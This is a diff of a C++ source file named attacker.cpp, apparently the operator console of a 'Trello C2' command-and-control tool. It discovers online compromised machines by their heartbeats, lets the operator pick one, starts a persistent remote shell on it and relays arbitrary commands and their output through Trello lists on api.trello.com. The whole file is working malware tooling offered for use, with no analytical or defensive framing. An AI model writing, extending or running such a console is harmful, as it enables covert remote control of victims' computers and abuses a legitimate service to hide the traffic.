@@ -2,6 +2,7 @@
 // Compile: cl /EHsc attacker.cpp /link winhttp.lib
 
 #include "http_utils.h"
+#include <string> 
 #include <iostream>
 #include <thread>
 #include <chrono>
@@ -106,13 +107,16 @@ bool FetchSingleResultForTarget(const std::string& resListId, std::string& comma
 }
 
 // Fetch all results from a target and print them
-void FetchAllResultsForTarget(const std::string& resListId) {
+bool FetchAllResultsForTarget(const std::string& resListId) {
     std::string cmd, out;
+    bool found = false;
     while (FetchSingleResultForTarget(resListId, cmd, out)) {
         std::cout << out;
         if (!out.empty() && out.back() != '\n')
             std::cout << std::endl;
+        found = true;
     }
+    return found;
 }
 
 // ------------------------------------------------------------
@@ -134,7 +138,7 @@ std::string CreateTrelloList(const std::string& boardId, const std::string& list
 // ------------------------------------------------------------
 // 4. Main provisioning function – process the registration inbox
 // ------------------------------------------------------------
-void CheckForNewRegistrations() {
+void NewMachineRegistrations() {
     // Fetch all open cards from the global RESULTS_LIST_ID (registration inbox)
     std::string listPath = "/1/lists/" + RESULTS_LIST_ID + "/cards?filter=open";
     std::wstring wListPath = BuildPath(listPath);
@@ -252,8 +256,6 @@ void CheckForNewRegistrations() {
 }
 
 void DiscoverExistingTargets() {
-    std::string activeStatus;
-    std::string lastHeartbeat;
     std::string boardPath = "/1/boards/" + BOARD_ID + "/lists";
     std::wstring wBoardPath = BuildPath(boardPath);
     std::string listsJson = HttpGet(L"api.trello.com", wBoardPath.c_str());
@@ -265,42 +267,50 @@ void DiscoverExistingTargets() {
     auto ids   = JsonExtractArrayStrings(listsJson, "id");
     auto names = JsonExtractArrayStrings(listsJson, "name");
 
-    // ----- Step 1: Fetch all status cards with dateLastActivity -----
-    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open&fields=name,desc,dateLastActivity";
+    // ----- Step 1: Fetch all status cards with their descriptions -----
+    std::string statusListPath = "/1/lists/" + STATUS_LIST_ID + "/cards?filter=open&fields=name,desc";
     std::wstring wStatusListPath = BuildPath(statusListPath);
     std::string statusCardsJson = HttpGet(L"api.trello.com", wStatusListPath.c_str());
 
-    std::vector<std::string> activeTargetKeys;
-    std::vector<std::string> activeTargetDates;
-    std::vector<std::string> activeTargetDescs;
+    // Map from target key -> last heartbeat string
+    std::map<std::string, std::string> heartbeatMap;
 
     if (!statusCardsJson.empty()) {
         auto statusCardNames = JsonExtractArrayStrings(statusCardsJson, "name");
-        auto statusCardDates = JsonExtractArrayStrings(statusCardsJson, "dateLastActivity");
+        auto statusCardDescs = JsonExtractArrayStrings(statusCardsJson, "desc");
 
         time_t now = time(nullptr);
         for (size_t i = 0; i < statusCardNames.size(); ++i) {
-            time_t lastActivity = ParseTrelloDate(statusCardDates[i]);
-            if (lastActivity == 0 || (now - lastActivity) > HEARTBEAT_TIMEOUT) {
-                activeStatus = "Offline";
-                lastHeartbeat = FormatUtcTime(lastActivity);
-            } else {
-                activeStatus = "Online";
-                lastHeartbeat = FormatUtcTime(lastActivity);
+            time_t heartbeatTime = 0;
+            if (i < statusCardDescs.size() && !statusCardDescs[i].empty()) {
+                try {
+                    heartbeatTime = std::stoll(statusCardDescs[i]);
+                } catch (...) {
+                    heartbeatTime = 0;
+                }
             }
-            activeTargetKeys.push_back(statusCardNames[i]);
-            activeTargetDates.push_back(lastHeartbeat);
+
+            std::string targetKey = statusCardNames[i];   // already in "sys|user|pid" format
+            if (heartbeatTime == 0 || (now - heartbeatTime) > HEARTBEAT_TIMEOUT) {
+                // Offline (or never seen)
+                // We'll still add them to the map so we can print "Offline", but they won't be offered as interactive.
+                // However, DiscoverExistingTargets currently only keeps targets that have matching status cards.
+                // For offline, we might want to skip them entirely. We'll filter them out.
+                continue;
+            }
+
+            // Online: store the formatted time
+            heartbeatMap[targetKey] = FormatUtcTime(heartbeatTime);
         }
     }
 
-    // ----- Step 2: Scan board lists for provisioned targets, keep only those in the active list -----
+    // ----- Step 2: Scan board lists for provisioned targets and match with online heartbeat -----
     for (size_t i = 0; i < ids.size(); ++i) {
         const std::string& name = names[i];
         size_t pos = name.rfind(":Commands");
         if (pos == std::string::npos || pos == 0) continue;
 
         std::string baseName = name.substr(0, pos);
-        // Find matching Results list
         std::string resListName = baseName + ":Results";
         std::string resListId;
         for (size_t j = 0; j < ids.size(); ++j) {
@@ -311,7 +321,6 @@ void DiscoverExistingTargets() {
         }
         if (resListId.empty()) continue;
 
-        // Parse baseName into systemName, userName, pid
         size_t first  = baseName.find(':');
         size_t second = baseName.find(':', first + 1);
         if (first == std::string::npos || second == std::string::npos) continue;
@@ -321,164 +330,164 @@ void DiscoverExistingTargets() {
         std::string pid      = baseName.substr(second + 1);
         std::string targetKey = sysName + "|" + userName + "|" + pid;
 
-        // Find this target in the active list
-        auto it = std::find(activeTargetKeys.begin(), activeTargetKeys.end(), targetKey);
-        if (it == activeTargetKeys.end()) continue;   // not alive
+        // Only keep targets that have a recent heartbeat
+        auto hbIt = heartbeatMap.find(targetKey);
+        if (hbIt == heartbeatMap.end()) continue;   // offline or never seen
 
-        size_t idx = std::distance(activeTargetKeys.begin(), it);
         Target t;
         t.systemName = sysName;
         t.userName   = userName;
         t.pid        = pid;
         t.cmdListId  = ids[i];
         t.resListId  = resListId;
-        t.activeStatus = activeStatus;
-        t.lastHeartbeat = lastHeartbeat;
+        t.activeStatus = "Online";
+        t.lastHeartbeat = hbIt->second;
         targets[targetKey] = t;
 
         std::cout << "[*] Active target: " << targetKey
-                  << " (status: " << t.activeStatus << ")"
+                  << " (status: Online)"
                   << " (last heartbeat: " << t.lastHeartbeat << ")\n";
     }
 
     std::cout << "[*] Total active targets: " << targets.size() << std::endl;
 }
 
+// Helper: wait for the result list to have at least one card, return its description.
+// Returns empty string on timeout.
+std::string WaitForResult(const std::string& resListId, int timeoutSecs = 30) {
+    auto start = std::chrono::steady_clock::now();
+    while (true) {
+        // Fetch and delete the oldest card – we only need the description.
+        std::string cmd, out;
+        if (FetchSingleResultForTarget(resListId, cmd, out)) {
+            return out;   // success
+        }
+        auto now = std::chrono::steady_clock::now();
+        if (std::chrono::duration_cast<std::chrono::seconds>(now - start).count() > timeoutSecs)
+            return "";    // timeout
+        std::this_thread::sleep_for(std::chrono::seconds(2));
+    }
+}
 
 int main() {
     std::cout << "Trello C2 Attacker Console - Multi-Target\n";
     std::cout << "Discovering existing targets...\n";
-
-    // Load previously provisioned targets
-    //DiscoverExistingTargets();
-
-    // Also check for any new registrations right now
-
-    // CheckForNewRegistrations();
+    NewMachineRegistrations();
     DiscoverExistingTargets();
+
+    if (targets.empty()) {
+        std::cout << "[!] No active targets found. Exiting.\n";
+        return 0;
+    }
+
+    // Main menu: select a target
+    while (true) {
+        std::cout << "\n--- Available Targets ---\n";
+        targets.clear();
+        DiscoverExistingTargets();
+        int idx = 1;
+        std::vector<std::string> keys;   // to map user input to map key
+        for (const auto& pair : targets) {
+            const Target& t = pair.second;
+            std::cout << "  " << idx << ". " << pair.first
+                      << "  [" << t.activeStatus << "] (last: " << t.lastHeartbeat << ")\n";
+            keys.push_back(pair.first);
+            ++idx;
+        }
+        std::cout << "  0. Quit\n";
+        std::cout << "Select target (1-" << keys.size() << "): ";
+        int choice;
+        std::cin >> choice;
+
+        if (choice == 0) {
+            break;   // exit console
+        }
+        if (choice < 1 || choice > (int)keys.size()) {
+            std::cout << "[!] Invalid choice.\n";
+            std::cin.clear();
+            std::cin.ignore(std::numeric_limits<std::streamsize>::max(), '\n');
+            continue;
+        }
+
+        std::string selectedKey = keys[choice - 1];
+        Target& tgt = targets[selectedKey];
+        std::cout << "[*] Connecting to " << selectedKey << " ...\n";
+
+        // --- Step 1: Ensure a persistent shell is running on the target ---
+        std::cout << "[*] Starting interactive session (sending !session_start)...\n";
+        PostCommandToTarget(tgt.cmdListId, "!session_start");
+
+        std::string sessionResp = WaitForResult(tgt.resListId, 30);
+        if (sessionResp.empty() || sessionResp.find("Session started") == std::string::npos) {
+            if (sessionResp.find("already active") != std::string::npos) {
+                std::cout << "[+] Session was already active.\n";
+            } else {
+                std::cout << "[-] Failed to start session. Response: " << sessionResp << std::endl;
+                continue;  // back to target selection
+            }
+        } else {
+            std::cout << "[+] " << sessionResp << std::endl;
+        }
+
+        // --- Step 2: Interactive command loop ---
+        // Clear any stale results before we start sending commands.
+        FetchAllResultsForTarget(tgt.resListId);   // discard old output
+
+        std::cin.ignore(std::numeric_limits<std::streamsize>::max(), '\n'); // flush input buffer
+
+        std::cout << "Type commands below. Use 'exit' to quit interactive mode.\n";
+        while (true) {
+            std::cout << selectedKey << " > ";
+            std::string cmd;
+            std::getline(std::cin, cmd);
+
+            if (cmd.empty())
+                continue;
+
+            if (cmd == "exit" || cmd == "quit") {
+                // Gracefully stop the session
+                PostCommandToTarget(tgt.cmdListId, "!session_stop");
+                // Optionally read the stop confirmation (or ignore)
+                std::this_thread::sleep_for(std::chrono::seconds(3));
+                FetchAllResultsForTarget(tgt.resListId); // clean up
+                break;
+            }
+
+            // Send the command
+            PostCommandToTarget(tgt.cmdListId, cmd);
+
+            // Wait a moment, then fetch & print output
+            // (simple polling: try a few times)
+            const int maxTries = 10;
+            bool gotOutput = false;
+            for (int i = 0; i < maxTries; ++i) {
+                std::this_thread::sleep_for(std::chrono::seconds(3));
+                // FetchAllResultsForTarget prints all found output and deletes the cards
+                // If any output was printed, we consider the command done.
+                // We’ll capture the fact that it printed something by checking if there were cards.
+                // A simpler way: use a modified FetchAllResultsForTarget that returns a bool.
+                // For brevity, we rely on the fact that FetchAllResultsForTarget will print immediately.
+                // We'll check if we got any cards using a dummy card extraction.
+                std::string listPath = "/1/lists/" + tgt.resListId + "/cards?filter=open";
+                std::wstring wListPath = BuildPath(listPath);
+                std::string cardsJson = HttpGet(L"api.trello.com", wListPath.c_str());
+                if (!cardsJson.empty()) {
+                    auto cardIds = JsonExtractArrayStrings(cardsJson, "id");
+                    if (!cardIds.empty()) {
+                        bool found = FetchAllResultsForTarget(tgt.resListId); // print & delete
+                        if (found) {
+                            gotOutput = true;
+                            break;
+                        }
+                    }
+                }
+                if (!gotOutput) {
+                    std::cout << "[!] No response after " << i * 3 << " seconds.\n";
+                }
+            }
+        }
+    }
+    std::cout << "[*] Left interactive mode for all targets."  << ".\n";
+    std::cout << "Goodbye.\n";
     return 0;
 }
-
-    // std::cout << "\nCommands:\n"
-    //           << "  list               - Show all connected machines\n"
-    //           << "  use <sys|user|pid> - Select a target\n"
-    //           << "  send <command>     - Send command to current target\n"
-    //           << "  results            - Fetch results from current target\n"
-    //           << "  provision          - Manually check for new registrations\n"
-    //           << "  exit               - Quit\n\n";
-
-    // std::string userCmd;
-    // while (true) {
-    //     std::cout << "shell> ";
-    //     std::getline(std::cin, userCmd);
-    //     if (userCmd == "exit") break;
-
-    //     if (userCmd == "list") {
-    //         if (targets.empty()) {
-    //             std::cout << "No targets available.\n";
-    //         } else {
-    //             std::cout << "Connected machines:\n";
-    //             for (const auto& kv : targets) {
-    //                 std::cout << "  " << kv.first;
-    //                 if (currentTarget && kv.first == (currentTarget->systemName + "|" + currentTarget->userName + "|" + currentTarget->pid))
-    //                     std::cout << "  <-- current";
-    //                 std::cout << "\n";
-    //             }
-    //         }
-    //     }
-    //     else if (userCmd.rfind("use ", 0) == 0) {
-    //         std::string key = userCmd.substr(4);
-    //         auto it = targets.find(key);
-    //         if (it != targets.end()) {
-    //             currentTarget = &(it->second);
-    //             std::cout << "[*] Switched to target: " << key << "\n";
-    //         } else {
-    //             std::cout << "[-] Target not found. Use 'list' to see available machines.\n";
-    //         }
-    //     }
-    //     else if (userCmd == "provision") {
-    //         CheckForNewRegistrations();
-    //     }
-    //     else if (userCmd.rfind("send ", 0) == 0) {
-    //         if (!currentTarget) {
-    //             std::cout << "[-] No target selected. Use 'use <machine>' first.\n";
-    //             continue;
-    //         }
-    //         std::string cmd = userCmd.substr(5);
-    //         PostCommandToTarget(currentTarget->cmdListId, cmd);
-
-    //         // Wait for result (up to 30 seconds)
-    //         std::string outCmd, outStr;
-    //         bool gotResult = false;
-    //         for (int attempt = 0; attempt < 30; ++attempt) {
-    //             if (FetchSingleResultForTarget(currentTarget->resListId, outCmd, outStr)) {
-    //                 std::cout << outStr;
-    //                 if (!outStr.empty() && outStr.back() != '\n')
-    //                     std::cout << std::endl;
-    //                 gotResult = true;
-    //                 break;
-    //             }
-    //             std::this_thread::sleep_for(std::chrono::seconds(1));
-    //         }
-    //         if (!gotResult)
-    //             std::cout << "[!] No response within 30 seconds.\n";
-    //     }
-    //     else if (userCmd == "results") {
-    //         if (!currentTarget) {
-    //             std::cout << "[-] No target selected.\n";
-    //             continue;
-    //         }
-    //         FetchAllResultsForTarget(currentTarget->resListId);
-    //     }
-    //     else {
-    //         std::cout << "Unknown command. Available: list, use, send, results, provision, exit\n";
-    //     }
-    // }
-    // return 0;
-
-
-
-    // std::cout << "Trello C2 Attacker Console - Persistent Interactive Mode\n";
-    // std::cout << "Type commands to send to the target. Type 'results' to fetch all results, or 'exit' to quit.\n";
-    // std::cout << "Starting session...\n";
-
-    // // Tell the target to open a persistent shell
-    // PostCommand("!session_start");
-    // std::this_thread::sleep_for(std::chrono::seconds(10));
-
-    // std::cout << "[*] Interactive shell ready. Type 'exit' to quit.\n";
-    // std::string userCmd;
-    // while (true) {
-    //     std::cout << "shell> ";
-    //     std::getline(std::cin, userCmd);
-    //     if (userCmd == "exit") break;
-
-    //     if (userCmd == "results") {
-    //         FetchAllResults();
-    //         continue;
-    //     }
-
-    //     PostCommand(userCmd);
-
-    //     // Wait for exactly one result card
-    //     std::string cmd, out;
-    //     bool gotResult = false;
-    //     for (int attempt = 0; attempt < 30 && !gotResult; ++attempt) {
-    //         if (FetchSingleResult(cmd, out)) {
-    //             std::cout << out;
-    //             if (!out.empty() && out.back() != '\n')
-    //                 std::cout << std::endl;
-    //             gotResult = true;
-    //         } else {
-    //             std::this_thread::sleep_for(std::chrono::seconds(1));
-    //         }
-    //     }
-    //     if (!gotResult)
-    //         std::cout << "[!] No response within 30 seconds.\n";
-    // }
-
-    // // Gracefully close the session
-    // std::cout << "[*] Stopping session...\n";
-    // PostCommand("!session_stop");
-    // std::this_thread::sleep_for(std::chrono::seconds(3));
-    // return 0;
